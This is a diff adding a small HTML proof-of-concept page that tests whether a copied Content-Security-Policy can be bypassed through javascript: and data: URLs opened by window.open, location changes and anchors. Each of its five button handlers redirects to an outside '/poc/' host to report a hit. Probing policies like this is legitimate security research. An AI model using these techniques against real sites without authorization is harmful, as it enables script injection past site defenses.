@@ -1,0 +1,18 @@
+<!doctype html><html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8">
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'nonce-test123' 'strict-dynamic' https://js.stripe.com 'unsafe-eval' https://cdn.cookielaw.org; frame-src https://js.stripe.com https://*.js.stripe.com https://hooks.stripe.com https://legal.cameo.com; object-src 'none'; base-uri 'self'; form-action 'self'; frame-ancestors 'none'">
+<title>CSP window.open URL scheme test 2</title></head><body>
+<h1>Test CSP2</h1>
+<button id="j">js noopener</button>
+<button id="j2">js plain</button>
+<button id="d">data plain</button>
+<button id="l">location js</button>
+<button id="a">anchor js</button>
+<script nonce="test123">
+var H='https://tanknight.blog/poc/p/ppzw7pvuji/csp.html?hit=';
+document.getElementById('j').onclick=function(){try{window.open('javascript:location="'+H+'js-noopener"','_blank','noopener,noreferrer');document.title='clicked-js-noopener';}catch(e){document.title='err '+e}};
+document.getElementById('j2').onclick=function(){try{window.open('javascript:location="'+H+'js-plain"','_blank');document.title='clicked-js-plain';}catch(e){document.title='err '+e}};
+document.getElementById('d').onclick=function(){try{window.open('data:text/html,<script>location="'+H+'data-plain"<\/script>','_blank');document.title='clicked-data-plain';}catch(e){document.title='err '+e}};
+document.getElementById('l').onclick=function(){try{location.href='javascript:location="'+H+'loc-js"';}catch(e){document.title='err '+e}};
+document.getElementById('a').onclick=function(){var a=document.createElement('a');a.href='javascript:location="'+H+'anchor-js"';a.target='_blank';a.rel='noopener noreferrer';document.body.appendChild(a);a.click();document.title='clicked-anchor';};
+</script></body></html>
